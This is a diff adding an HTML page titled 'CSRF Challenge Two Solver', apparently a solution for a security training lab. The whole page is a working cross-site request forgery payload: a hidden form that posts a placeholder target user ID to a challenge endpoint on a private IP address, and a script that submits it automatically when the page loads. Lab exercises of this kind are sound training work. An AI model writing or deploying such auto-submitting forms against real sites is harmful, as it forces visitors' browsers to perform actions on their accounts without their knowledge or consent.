@@ -1,0 +1,20 @@
+<!DOCTYPE html>
+<html>
+	<head>
+		    <title>CSRF Challenge Two Solver</title>
+	</head>
+	<body>
+		    <h1>Processing...</h1>
+		        
+		        <form name="csrfForm" action="https://192.168.1.5/user/csrfchallengetwo/plusplus" method="POST">
+				        <input type="hidden" name="userId" value="YOUR_TARGET_USER_ID" />
+					        
+					        <input type="submit" style="display:none;" />
+						    </form>
+
+						        <script>
+								        // Automatically submit the form as soon as the page loads
+								        document.csrfForm.submit();
+									    </script>
+	</body>
+</html>
